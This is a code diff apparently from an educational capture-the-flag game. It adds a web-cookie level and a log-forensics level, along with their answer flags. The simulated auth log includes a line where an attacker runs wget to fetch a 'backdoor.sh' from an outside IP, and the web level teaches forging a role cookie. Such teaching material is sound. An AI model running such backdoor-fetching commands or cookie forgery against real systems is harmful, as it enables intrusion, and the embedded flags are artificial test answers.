@@ -11,11 +11,17 @@ L.missions = {
 	{ id = "L2", name = "Level 2: Cipher Cottage", topic = "Codebreaking", xp = 200, where = "East along Main Street",
 		brief = "Grandma hides everything in codes. Crack the door code, then decode her four messages.",
 		flag = "FLAG{never_roll_your_own_crypto}" },
+	{ id = "L4", name = "Level 4: The Web Lab", topic = "Websites and cookies", xp = 250, where = "East side of the ring",
+		brief = "A smart home's web dashboard has a hidden admin panel. Read the page source, follow the clues, and get in.",
+		flag = "FLAG{never_trust_a_cookie}" },
+	{ id = "L5", name = "Level 5: The Detective Den", topic = "Logs and forensics", xp = 300, where = "South-west side of the ring",
+		brief = "Someone broke into a server last night. Dig through the login log and name the attacker's IP address.",
+		flag = "FLAG{203_0_113_66}" },
 	{ id = "BOSS", name = "Level 3: The Mansion", topic = "Everything so far", xp = 500, where = "North, across the street",
 		brief = "Find a way into the cave under the mansion, beat the laser corridor and open the vault.",
 		flag = "FLAG{i_am_the_night}" },
 	{ id = "TOWER", name = "FINAL BOSS: The Tower", topic = "Phishing, hashes, traps, bombs", xp = 1000, where = "Far east along Main Street",
-		brief = "Five floors of puzzles and death traps. Clear Levels 1 and 2 to get in. Each floor gives you one piece of the master password.",
+		brief = "Five floors of puzzles and death traps. Clear Levels 1, 2, 4 and 5 to get in. Each floor gives you one piece of the master password.",
 		flag = "FLAG{you_beat_the_tower}" },
 }
 
@@ -79,13 +85,51 @@ L.hosts = {
 		hint = "One message per tool. For the Caesar one, Grandma's favourite number is on the wall, and you need to shift BACK.",
 	},
 
+	-- Level 4: the Web Lab
+	["web-kiosk"] = {
+		title = "SMARTHOME.LOCAL",
+		banner = "This house's web dashboard. You are browsing as a guest. Try: curl /",
+		pages = {
+			["/"] = "<html>\n  <h1>SmartHome Dashboard</h1>\n  <p>Welcome, guest! Lights: ON  Heating: 21C</p>\n  <!-- dev note: hid the admin page from search engines, see robots.txt -->\n</html>",
+			["/robots.txt"] = "User-agent: *\nDisallow: /admin-panel",
+			["/admin-panel"] = {
+				cookie = { "role", "admin" },
+				denied = "403 Forbidden\nYou are: guest\n(your browser sent the cookie role=guest)",
+				body = "ADMIN PANEL\nWelcome back, admin.\nFLAG{never_trust_a_cookie}\n\nThe server believed the cookie you sent. Real sites keep who-you-are on the server.",
+			},
+		},
+		hint = "Read the page source (curl /), follow the dev note, then look at how the site decides who you are.",
+	},
+
+	-- Level 5: the Detective Den
+	["detective-pc"] = {
+		title = "INCIDENT RESPONSE",
+		banner = "Someone broke into this server last night. Find out who. Try: ls",
+		files = {
+			["readme.txt"] = "An attacker guessed passwords until one worked.\nFind the IP address that FAILED again and again and then got IN.\nTool: grep <word> <file>\nThe flag is the IP with underscores, e.g. FLAG{10_0_0_1}",
+			["auth.log"] = (function()
+				local lines = {}
+				local function add(t, msg) table.insert(lines, "Nov 29 " .. t .. " sshd: " .. msg) end
+				add("21:02:11", "Accepted password for kevin from 192.168.1.20")
+				for i = 1, 6 do add(string.format("22:%02d:%02d", 10 + i, i * 7 % 60), "Failed password for root from 198.51.100.23") end
+				add("22:31:40", "Accepted password for kevin from 192.168.1.20")
+				for i = 1, 12 do add(string.format("23:%02d:%02d", 20 + i, i * 13 % 60), "Failed password for admin from 203.0.113.66") end
+				add("23:33:05", "Accepted password for admin from 203.0.113.66")
+				add("23:34:12", "admin ran: wget http://203.0.113.66/backdoor.sh")
+				add("23:59:59", "Failed password for guest from 192.0.2.14")
+				return table.concat(lines, "\n")
+			end)(),
+		},
+		hint = "grep Accepted auth.log shows who got in. grep Failed auth.log shows who was guessing. Which IP is in both?",
+	},
+
 	-- FINAL BOSS: the tower
 	["tower-gate"] = {
 		title = "TOWER GATE",
-		banner = "Badge reader. Only agents who cleared Levels 1 and 2 may enter. Type 'access'.",
-		requires = { "L1", "L2" },
+		banner = "Badge reader. Only agents who cleared Levels 1, 2, 4 and 5 may enter. Type 'access'.",
+		requires = { "L1", "L2", "L4", "L5" },
 		onSuccess = "open:Tower", successText = "The gate grinds open. Good luck.",
-		hint = "Finish the Password House and the Cipher Cottage, hand in both flags, then come back.",
+		hint = "Finish Levels 1, 2, 4 and 5 and hand in their flags at HQ, then come back.",
 	},
 	["tower-f1"] = {
 		title = "LOBBY MAIL",
